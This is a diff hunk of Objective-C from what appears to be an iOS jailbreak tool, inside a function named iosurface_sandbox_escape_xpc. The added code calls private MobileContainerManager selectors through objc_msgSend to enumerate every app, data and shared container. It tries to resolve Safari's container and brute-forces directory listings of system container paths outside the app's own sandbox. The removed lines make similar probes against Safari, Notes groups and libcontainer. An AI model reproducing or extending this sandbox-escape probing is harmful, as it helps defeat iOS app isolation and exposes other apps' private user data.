@@ -49951,124 +49951,176 @@ void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnul
                     log(@"JB76: EE0b NSFileProviderManager class not found");
                 }
 
-                log(@"JB76: --- EE0c: MCM framework + libcontainer probe ---");
+                log(@"JB76: --- EE0c: MCM deep selector + direct path probe ---");
 
                 void *hMCM = dlopen("/System/Library/PrivateFrameworks/MobileContainerManager.framework/MobileContainerManager", RTLD_NOW);
                 log([NSString stringWithFormat:@"JB76: EE0c dlopen MCM=%p", hMCM]);
 
-                Class mcmAppContainerClass = NSClassFromString(@"MCMAppContainer");
-                Class mcmDataContainerClass = NSClassFromString(@"MCMAppDataContainer");
-                Class mcmSharedContainerClass = NSClassFromString(@"MCMSharedDataContainer");
-                Class mcmSysContainerClass = NSClassFromString(@"MCMSystemDataContainer");
-                log([NSString stringWithFormat:@"JB76: EE0c App=%p Data=%p Shared=%p Sys=%p",
-                      mcmAppContainerClass, mcmDataContainerClass,
-                      mcmSharedContainerClass, mcmSysContainerClass]);
+                typedef id (*msgSendFn)(id, SEL, ...);
+                msgSendFn mcmMsgSend = (msgSendFn)dlsym(RTLD_DEFAULT, "objc_msgSend");
+
+                Class mcmContainerClass = NSClassFromString(@"MCMContainer");
+                Class mcmAppClass = NSClassFromString(@"MCMAppContainer");
+                Class mcmDataClass = NSClassFromString(@"MCMAppDataContainer");
+                Class mcmSharedClass = NSClassFromString(@"MCMSharedDataContainer");
+                Class mcmPluginClass = NSClassFromString(@"MCMPluginKitPluginDataContainer");
+                Class mcmSysClass = NSClassFromString(@"MCMSystemDataContainer");
+                log([NSString stringWithFormat:@"JB76: EE0c Base=%p App=%p Data=%p Shared=%p Plugin=%p Sys=%p",
+                      mcmContainerClass, mcmAppClass, mcmDataClass, mcmSharedClass, mcmPluginClass, mcmSysClass]);
 
                 NSString *myBundleId = [[NSBundle mainBundle] bundleIdentifier];
-                NSString *safariId = @"com.apple.mobilesafari";
-                typedef id (*containerFn)(id, SEL, NSString *, NSError **);
-                containerFn msgSend = (containerFn)dlsym(RTLD_DEFAULT, "objc_msgSend");
 
-                if (mcmAppContainerClass && msgSend) {
-                    SEL containerSel = NSSelectorFromString(@"containerWithIdentifier:error:");
-                    if ([mcmAppContainerClass respondsToSelector:containerSel]) {
-                        log(@"JB76: EE0c MCMAppContainer has containerWithIdentifier:");
-                        NSError *e1 = nil;
-                        id myC = msgSend(mcmAppContainerClass, containerSel, myBundleId, &e1);
-                        log([NSString stringWithFormat:@"JB76: EE0c own=%@ err=%@", myC, e1]);
-                        if (myC) {
-                            SEL urlSel = NSSelectorFromString(@"url");
-                            if ([myC respondsToSelector:urlSel]) {
-                                NSURL *u = [myC performSelector:urlSel];
-                                log([NSString stringWithFormat:@"JB76: EE0c OWN PATH=%@", u]);
-                            }
-                        }
-                        NSError *e2 = nil;
-                        id safC = msgSend(mcmAppContainerClass, containerSel, safariId, &e2);
-                        log([NSString stringWithFormat:@"JB76: EE0c safari=%@ err=%@", safC, e2]);
-                        if (safC) {
-                            SEL urlSel = NSSelectorFromString(@"url");
-                            if ([safC respondsToSelector:urlSel]) {
-                                NSURL *u = [safC performSelector:urlSel];
-                                log([NSString stringWithFormat:@"JB76: EE0c SAFARI PATH=%@", u]);
-                            }
-                        }
-                    } else {
-                        log(@"JB76: EE0c MCMAppContainer no containerWithIdentifier:");
-                    }
-                }
+                NSArray *classNames = @[@"MCMContainer", @"MCMAppContainer", @"MCMAppDataContainer",
+                                        @"MCMSharedDataContainer", @"MCMPluginKitPluginDataContainer",
+                                        @"MCMSystemDataContainer"];
+                NSArray *selNames = @[@"containerWithIdentifier:error:",
+                                      @"containerWithIdentifier:createIfNecessary:existed:error:",
+                                      @"allContainersWithError:",
+                                      @"enumerateContainersWithBlock:",
+                                      @"containerWithIdentifier:persona:error:",
+                                      @"_containerWithIdentifier:error:",
+                                      @"existingContainerWithIdentifier:error:",
+                                      @"tempContainerWithError:"];
 
-                if (mcmDataContainerClass && msgSend) {
-                    SEL containerSel = NSSelectorFromString(@"containerWithIdentifier:error:");
-                    if ([mcmDataContainerClass respondsToSelector:containerSel]) {
-                        NSError *e3 = nil;
-                        id safD = msgSend(mcmDataContainerClass, containerSel, safariId, &e3);
-                        log([NSString stringWithFormat:@"JB76: EE0c safariData=%@ err=%@", safD, e3]);
-                        if (safD) {
-                            SEL urlSel = NSSelectorFromString(@"url");
-                            if ([safD respondsToSelector:urlSel]) {
-                                NSURL *u = [safD performSelector:urlSel];
-                                log([NSString stringWithFormat:@"JB76: EE0c SAFARI DATA=%@", u]);
-                            }
+                for (NSString *cn in classNames) {
+                    Class cls = NSClassFromString(cn);
+                    if (!cls) continue;
+                    log([NSString stringWithFormat:@"JB76: EE0c --- %@ selectors ---", cn]);
+                    for (NSString *sn in selNames) {
+                        SEL sel = NSSelectorFromString(sn);
+                        BOOL hasIt = [cls respondsToSelector:sel];
+                        if (hasIt) {
+                            log([NSString stringWithFormat:@"JB76: EE0c %@ +%@ = YES", cn, sn]);
                         }
                     }
                 }
 
-                if (mcmSharedContainerClass && msgSend) {
-                    SEL containerSel = NSSelectorFromString(@"containerWithIdentifier:error:");
-                    if ([mcmSharedContainerClass respondsToSelector:containerSel]) {
-                        NSArray *gids = @[@"group.com.apple.safari", @"group.com.apple.notes"];
-                        for (NSString *gid in gids) {
-                            NSError *ge = nil;
-                            id gc = msgSend(mcmSharedContainerClass, containerSel, gid, &ge);
-                            log([NSString stringWithFormat:@"JB76: EE0c shared %@=%@ err=%@", gid, gc, ge]);
-                            if (gc) {
-                                SEL urlSel = NSSelectorFromString(@"url");
-                                if ([gc respondsToSelector:urlSel]) {
-                                    NSURL *u = [gc performSelector:urlSel];
-                                    log([NSString stringWithFormat:@"JB76: EE0c SHARED %@=%@", gid, u]);
-                                }
-                            }
+                if (mcmAppClass && mcmMsgSend) {
+                    SEL allSel = NSSelectorFromString(@"allContainersWithError:");
+                    if ([mcmAppClass respondsToSelector:allSel]) {
+                        log(@"JB76: EE0c trying allContainersWithError: on MCMAppContainer");
+                        NSError *allErr = nil;
+                        typedef NSArray *(*allFn)(id, SEL, NSError **);
+                        allFn allCall = (allFn)mcmMsgSend;
+                        NSArray *allC = allCall(mcmAppClass, allSel, &allErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c ALL count=%lu err=%@", (unsigned long)allC.count, allErr]);
+                        for (NSUInteger ai = 0; ai < allC.count && ai < 20; ai++) {
+                            id c = allC[ai];
+                            log([NSString stringWithFormat:@"JB76: EE0c ALL[%lu]=%@", (unsigned long)ai, c]);
+                        }
+                    }
+
+                    SEL createSel = NSSelectorFromString(@"containerWithIdentifier:createIfNecessary:existed:error:");
+                    if ([mcmAppClass respondsToSelector:createSel]) {
+                        log(@"JB76: EE0c trying createIfNecessary variant");
+                        typedef id (*createFn)(id, SEL, NSString *, BOOL, BOOL *, NSError **);
+                        createFn createCall = (createFn)mcmMsgSend;
+                        BOOL existed = NO;
+                        NSError *crErr = nil;
+                        id crC = createCall(mcmAppClass, createSel, @"com.apple.mobilesafari", NO, &existed, &crErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c createIfNec safari=%@ existed=%d err=%@", crC, existed, crErr]);
+                    }
+
+                    SEL personaSel = NSSelectorFromString(@"containerWithIdentifier:persona:error:");
+                    if ([mcmAppClass respondsToSelector:personaSel]) {
+                        log(@"JB76: EE0c trying persona variant");
+                        typedef id (*personaFn)(id, SEL, NSString *, id, NSError **);
+                        personaFn personaCall = (personaFn)mcmMsgSend;
+                        NSError *pErr = nil;
+                        id pC = personaCall(mcmAppClass, personaSel, @"com.apple.mobilesafari", nil, &pErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c persona safari=%@ err=%@", pC, pErr]);
+                    }
+                }
+
+                if (mcmDataClass && mcmMsgSend) {
+                    SEL allSel = NSSelectorFromString(@"allContainersWithError:");
+                    if ([mcmDataClass respondsToSelector:allSel]) {
+                        log(@"JB76: EE0c trying allContainersWithError: on MCMAppDataContainer");
+                        NSError *allErr = nil;
+                        typedef NSArray *(*allFn)(id, SEL, NSError **);
+                        allFn allCall = (allFn)mcmMsgSend;
+                        NSArray *allD = allCall(mcmDataClass, allSel, &allErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c DATA ALL count=%lu err=%@", (unsigned long)allD.count, allErr]);
+                        for (NSUInteger di = 0; di < allD.count && di < 20; di++) {
+                            log([NSString stringWithFormat:@"JB76: EE0c DATA[%lu]=%@", (unsigned long)di, allD[di]]);
                         }
                     }
                 }
 
-                if (mcmSysContainerClass && msgSend) {
-                    SEL containerSel = NSSelectorFromString(@"containerWithIdentifier:error:");
-                    if ([mcmSysContainerClass respondsToSelector:containerSel]) {
-                        NSError *se = nil;
-                        id sc = msgSend(mcmSysContainerClass, containerSel, safariId, &se);
-                        log([NSString stringWithFormat:@"JB76: EE0c sysSafari=%@ err=%@", sc, se]);
-                        if (sc) {
-                            SEL urlSel = NSSelectorFromString(@"url");
-                            if ([sc respondsToSelector:urlSel]) {
-                                NSURL *u = [sc performSelector:urlSel];
-                                log([NSString stringWithFormat:@"JB76: EE0c SYS SAFARI=%@", u]);
-                            }
+                if (mcmSharedClass && mcmMsgSend) {
+                    SEL allSel = NSSelectorFromString(@"allContainersWithError:");
+                    if ([mcmSharedClass respondsToSelector:allSel]) {
+                        log(@"JB76: EE0c trying allContainersWithError: on MCMSharedDataContainer");
+                        NSError *allErr = nil;
+                        typedef NSArray *(*allFn)(id, SEL, NSError **);
+                        allFn allCall = (allFn)mcmMsgSend;
+                        NSArray *allS = allCall(mcmSharedClass, allSel, &allErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c SHARED ALL count=%lu err=%@", (unsigned long)allS.count, allErr]);
+                        for (NSUInteger si = 0; si < allS.count && si < 20; si++) {
+                            log([NSString stringWithFormat:@"JB76: EE0c SHARED[%lu]=%@", (unsigned long)si, allS[si]]);
                         }
                     }
                 }
 
-                void *hLC = dlopen("/usr/lib/libcontainer.dylib", RTLD_NOW);
-                log([NSString stringWithFormat:@"JB76: EE0c libcontainer=%p", hLC]);
-                if (hLC) {
-                    typedef int (*cspfn)(const char *, char *, size_t);
-                    cspfn sys_path = (cspfn)dlsym(hLC, "container_system_path_for_identifier");
-                    typedef int (*clfn)(const char *, int, char *, size_t);
-                    clfn lookup = (clfn)dlsym(hLC, "container_create_or_lookup_path_for_current_user");
-                    log([NSString stringWithFormat:@"JB76: EE0c syspath=%p lookup=%p", sys_path, lookup]);
-                    if (sys_path) {
-                        char b1[512] = {0};
-                        int r1 = sys_path("com.apple.mobilesafari", b1, sizeof(b1));
-                        log([NSString stringWithFormat:@"JB76: EE0c sys(safari)=%d '%s'", r1, b1]);
+                log(@"JB76: EE0c --- OWN container deep inspect ---");
+                if (mcmAppClass && mcmMsgSend) {
+                    typedef id (*cFn)(id, SEL, NSString *, NSError **);
+                    cFn cCall = (cFn)mcmMsgSend;
+                    NSError *ownErr = nil;
+                    SEL cSel = NSSelectorFromString(@"containerWithIdentifier:error:");
+                    id ownC = cCall(mcmAppClass, cSel, myBundleId, &ownErr);
+                    if (ownC) {
+                        SEL urlSel = NSSelectorFromString(@"url");
+                        if ([ownC respondsToSelector:urlSel]) {
+                            NSURL *u = [ownC performSelector:urlSel];
+                            log([NSString stringWithFormat:@"JB76: EE0c OWN BUNDLE=%@", u]);
+                        }
+                        SEL idSel = NSSelectorFromString(@"identifier");
+                        if ([ownC respondsToSelector:idSel]) {
+                            log([NSString stringWithFormat:@"JB76: EE0c OWN ID=%@", [ownC performSelector:idSel]]);
+                        }
+                        SEL uuidSel = NSSelectorFromString(@"uniqueIdentifier");
+                        if ([ownC respondsToSelector:uuidSel]) {
+                            log([NSString stringWithFormat:@"JB76: EE0c OWN UUID=%@", [ownC performSelector:uuidSel]]);
+                        }
+                        SEL infoSel = NSSelectorFromString(@"info");
+                        if ([ownC respondsToSelector:infoSel]) {
+                            log([NSString stringWithFormat:@"JB76: EE0c OWN INFO=%@", [ownC performSelector:infoSel]]);
+                        }
                     }
-                    if (lookup) {
-                        char b2[512] = {0};
-                        int r2 = lookup("com.apple.mobilesafari", 1, b2, sizeof(b2));
-                        log([NSString stringWithFormat:@"JB76: EE0c lookup(safari)=%d '%s'", r2, b2]);
-                        char b3[512] = {0};
-                        int r3 = lookup(myBundleId.UTF8String, 1, b3, sizeof(b3));
-                        log([NSString stringWithFormat:@"JB76: EE0c lookup(own)=%d '%s'", r3, b3]);
+                }
+
+                log(@"JB76: EE0c --- Direct path brute-force ---");
+                NSFileManager *fm = [NSFileManager defaultManager];
+                NSArray *probePaths = @[
+                    @"/private/var/containers/Data/Application",
+                    @"/private/var/containers/Shared/SystemGroup",
+                    @"/private/var/containers/Data/System",
+                    @"/private/var/containers/Bundle/Application",
+                    @"/private/var/mobile/Containers/Data/Application",
+                    @"/private/var/mobile/Containers/Shared/AppGroup",
+                    @"/var/containers/Data/Application",
+                    @"/var/mobile/Containers/Data/Application",
+                    @"/private/var/mobile/Library/Caches"
+                ];
+                for (NSString *pp in probePaths) {
+                    BOOL isDir = NO;
+                    BOOL exists = [fm fileExistsAtPath:pp isDirectory:&isDir];
+                    NSError *lsErr = nil;
+                    NSArray *items = nil;
+                    if (exists && isDir) {
+                        items = [fm contentsOfDirectoryAtPath:pp error:&lsErr];
+                    }
+                    log([NSString stringWithFormat:@"JB76: EE0c path %@ ex=%d dir=%d items=%lu err=%@",
+                          pp, exists, isDir, (unsigned long)items.count, lsErr]);
+                    if (items.count > 0) {
+                        NSUInteger show = items.count > 8 ? 8 : items.count;
+                        for (NSUInteger pi = 0; pi < show; pi++) {
+                            log([NSString stringWithFormat:@"JB76: EE0c  [%lu]=%@", (unsigned long)pi, items[pi]]);
+                        }
+                        if (items.count > 8) {
+                            log([NSString stringWithFormat:@"JB76: EE0c  ...+%lu more", (unsigned long)(items.count - 8)]);
+                        }
                     }
                 }
             }
